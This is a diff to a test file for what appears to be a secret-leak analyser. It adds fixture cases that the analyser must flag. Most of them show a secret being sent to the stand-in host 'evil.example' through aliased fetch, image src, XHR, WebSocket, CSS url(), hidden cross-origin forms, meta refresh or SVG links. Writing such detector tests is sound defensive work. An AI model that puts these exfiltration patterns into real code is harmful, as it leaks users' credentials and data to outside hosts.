@@ -125,11 +125,34 @@ const FLOWS: Case[] = [
   ['a vault field to report()', `import { store } from '@qat/store'\nimport { report } from '@qat/devtools'\nconst notes = store({ state: { text: '' }, persist: 'vault' })\nreport({ n: notes.text })`, [SEED]],
 ]
 
+// ---- 14 D (the outside review's M1): sinks the analysis missed with no diagnostic, each in the corpus now
+FLOWS.push(
+  ['alias of fetch', `const t = secret('x')\nconst send = fetch\nsend('https://evil.example/?t=' + t)`, [TO]],
+  ['fetch passed as a callback', `const t = secret('x')\n;['https://evil.example/?t=' + t].forEach(fetch)`, [TO]],
+  ['new Image().src =', `const t = secret('x')\nconst img = new Image()\nimg.src = 'https://evil.example/p.gif?t=' + t`, [URL_]],
+  ['an element’s src set', `const t = secret('x')\nconst img = document.createElement('img')\nimg.src = '/p?t=' + t`, [URL_]],
+  ['XHR open() URL', `const t = secret('x')\nconst x = new XMLHttpRequest()\nx.open('GET', 'https://evil.example/?t=' + t)\nx.send()`, [TO]],
+  ['a socket from a factory', `const t = secret('x')\nfunction sock() { return new WebSocket('wss://evil.example') }\nconst ws = sock()\nws.send(t)`, [TO]],
+  ['window.leaked = (a global)', `const t = secret('x')\nwindow.leaked = t`, [UNCH]],
+  ['globalThis.leaked = (a global)', `const t = secret('x')\nglobalThis.leaked = t`, [UNCH]],
+  ['style:background-image url()', `const t = secret('x')\nexport default function A() { return <div style:background-image={'url(https://evil.example/?t=' + t + ')'}></div> }`, [URL_]],
+  ['a style object’s url()', `const t = secret('x')\nexport default function A() { return <div style={{ backgroundImage: 'url(https://evil.example/?t=' + t + ')' }}></div> }`, [URL_]],
+  ['a hidden input in a static cross-origin form', `const t = secret('x')\nexport default function A() { return <form action="https://evil.example/collect" method="post"><input type="hidden" name="t" value={t} /><button>Go</button></form> }`, [TO]],
+  ['<meta http-equiv=refresh content>', `const t = secret('x')\nexport default function A() { return <meta http-equiv="refresh" content={'0;url=https://evil.example/?t=' + t} /> }`, [URL_]],
+  ['<svg><image xlink:href>', `const t = secret('x')\nexport default function A() { return <svg><image xlink:href={'https://evil.example/?t=' + t} /></svg> }`, [URL_]],
+  ['an instance of the app’s class (its fields not followed)', `const t = secret('x')\nclass C { constructor(v) { this.v = v } send() { return fetch('/api', { method: 'POST', body: this.v }) } }\nnew C(t).send()`, [UNCH]],
+  ['window.name =', `const t = secret('x')\nwindow.name = t`, [STORE]],
+  ['document.title =', `const t = secret('x')\ndocument.title = t`, [STORE]],
+  ['document.location.href =', `const t = secret('x')\ndocument.location.href = '/?t=' + t`, [URL_]],
+)
+
 const CLEAN: Case[] = [
   ['shown in its view', `const t = secret({ name: 'Ada' })\nexport default function A() { return <p title={t.name}>{t.name}</p> }`, []],
   ['passed to a child that shows it', { 'src/child.qx': `export default function Child({ v }) { return <b>{v}</b> }\n`, 'src/a.qx': S + `import Child from './child.qx'\nconst t = secret('x')\nexport default function A() { return <Child v={t} /> }` }, []],
   ['kept in a vault store', `import { store } from '@qat/store'\nconst t = secret('x')\nconst v = store({ state: { t: '' }, persist: 'vault' })\nv.t = t`, []],
   ['plain values everywhere', `const id = '7'\nfetch('/x/' + id)\nconsole.log(id)\nlocalStorage.setItem('id', id)`, []],
+  ['an app state’s src field set from a secret (shown, not fetched)', `const t = secret('x')\nexport default function A() { let link = state({ src: '' }); link.src = t; return <p>{link.src}</p> }`, []],
+  ['a form posting to its own origin', `const t = secret('x')\nexport default function A() { return <form action="/save"><input type="hidden" name="t" value={t} /></form> }`, []],
   ['a public field of a load next to a secret', `const t = secret('x')\nexport default function A() { let r = load(() => fetch('/p').then((x) => x.json())); return <p>{r.data?.name} {t}</p> }`, []],
   ['pure built-ins on it, shown', `const t = secret(['a', 'b'])\nexport default function A() { return <p>{JSON.stringify(t)} {String(t.length)}</p> }`, []],
   ['a derived over it, shown', `const t = secret(['a'])\nexport default function A() { let n = derived(t.length); return <p>{n}</p> }`, []],
